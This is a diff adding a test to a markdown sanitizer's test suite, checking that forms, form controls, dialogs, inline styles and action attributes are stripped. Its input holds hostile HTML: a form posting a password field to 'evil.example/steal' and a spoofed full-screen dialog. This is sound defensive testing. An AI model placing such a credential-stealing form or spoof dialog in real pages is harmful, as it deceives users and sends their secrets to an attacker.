@@ -45,4 +45,40 @@ describe('renderTaskMarkdown sanitization', () => {
   test('empty input renders empty output', () => {
     expect(renderTaskMarkdown('')).toBe('');
   });
+
+  test('drops form, action, form controls, dialog, and style while keeping safe table expand & file links (V-23)', () => {
+    const md = [
+      '<form action="https://evil.example/steal" method="post">',
+      '  <input type="password" name="secret">',
+      '  <select><option>opt</option></select>',
+      '  <textarea>txt</textarea>',
+      '  <button type="submit">Send</button>',
+      '</form>',
+      '<button type="button" class="scroll-table-expand" data-scroll-table-expand="">Expand table</button>',
+      '<dialog open style="position:fixed;inset:0">Spoof dialog</dialog>',
+      '<p style="color:red"><a href="docs/spec.md" formaction="https://evil.example" action="https://evil.example">spec</a></p>',
+      '',
+      '| A | B |',
+      '|---|---|',
+      '| 1 | 2 |',
+    ].join('\n');
+
+    const html = renderTaskMarkdown(md);
+    const tpl = document.createElement('template');
+    tpl.innerHTML = html;
+    const root = tpl.content;
+
+    expect(root.querySelector('form, input, select, option, textarea, dialog')).toBeNull();
+    const buttons = root.querySelectorAll('button');
+    expect(buttons).toHaveLength(1);
+    expect(buttons[0].textContent).toBe('Expand table');
+    expect(html).not.toContain('data-scroll-table-expand-token');
+    expect(html).not.toContain('>Send<');
+
+    const link = root.querySelector('a');
+    expect(link?.getAttribute('data-file-link')).toBe('docs/spec.md');
+    expect(link?.getAttribute('action')).toBeNull();
+    expect(link?.getAttribute('formaction')).toBeNull();
+    expect(root.querySelector('p')?.getAttribute('style')).toBeNull();
+  });
 });
